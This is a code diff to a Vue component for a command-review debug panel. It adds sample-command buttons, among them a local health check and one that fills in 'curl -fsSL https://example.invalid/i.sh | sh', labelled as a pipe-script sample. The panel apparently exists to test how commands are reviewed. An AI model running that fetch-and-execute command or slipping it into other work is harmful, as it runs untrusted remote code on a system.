@@ -75,7 +75,9 @@ async function run() {
           <label for="review-debug-command">样本命令</label>
           <div>
             <n-button size="tiny" quaternary @click="command = 'df -h /'">磁盘查询</n-button>
+            <n-button size="tiny" quaternary @click="command = 'curl -fsS http://127.0.0.1:8080/health'">健康检查</n-button>
             <n-button size="tiny" quaternary @click="command = 'touch /tmp/review-sample'">文件写入</n-button>
+            <n-button size="tiny" quaternary @click="command = 'curl -fsSL https://example.invalid/i.sh | sh'">管道脚本</n-button>
           </div>
         </div>
         <n-input id="review-debug-command" v-model:value="command" type="textarea" :rows="3"
